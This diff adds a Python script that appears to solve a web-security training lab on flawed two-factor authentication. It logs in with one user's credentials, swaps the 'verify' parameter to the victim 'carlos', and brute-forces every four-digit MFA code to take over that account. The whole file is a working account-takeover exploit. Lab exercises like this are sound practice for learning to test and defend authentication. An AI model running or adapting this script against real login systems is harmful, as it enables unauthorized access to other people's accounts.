@@ -1,0 +1,53 @@
+
+import re
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+mfa_url = f"{base_url}/login2"
+VICTIM = "carlos"
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+session = requests.Session()
+
+
+page = session.get(login_url, timeout=30)
+data = {'username': 'wiener', 'password': 'peter'}
+token = get_csrf(page.text)
+if token:
+    data['csrf'] = token
+login = session.post(login_url, data=data, allow_redirects=False, timeout=30)
+if "login2" not in login.headers.get("Location", ""):
+    print(f"[*] Login did not reach the 2FA step. Status: {login.status_code}")
+    exit(1)
+print("[*] At the 2FA step as wiener.")
+
+
+session.get(f"{mfa_url}?verify={VICTIM}", timeout=30)
+print(f"[*] Requested a fresh 2FA code for {VICTIM}.")
+
+found_code = None
+for n in range(10000):
+    code = f"{n:04d}"
+    r = session.post(mfa_url, data={'mfa-code': code, 'verify': VICTIM},
+                     allow_redirects=False, timeout=30)
+    if r.status_code == 302 and "/login" not in r.headers.get("Location", ""):
+        found_code = code
+        print(f"[*] Valid 2FA code for {VICTIM}: {code}")
+        break
+    if n % 500 == 0:
+        print(f"[*] Tried {n} codes...")
+
+if found_code is None:
+    print("[*] No code accepted. Run the script again to request a fresh code.")
+    exit(1)
+
+account = session.get(f"{base_url}/my-account", timeout=30)
+if VICTIM in account.text:
+    print(f"[*] Account page for {VICTIM} loaded.")
+else:
+    print(f"[*] Account page did not show {VICTIM}. Status: {account.status_code}")
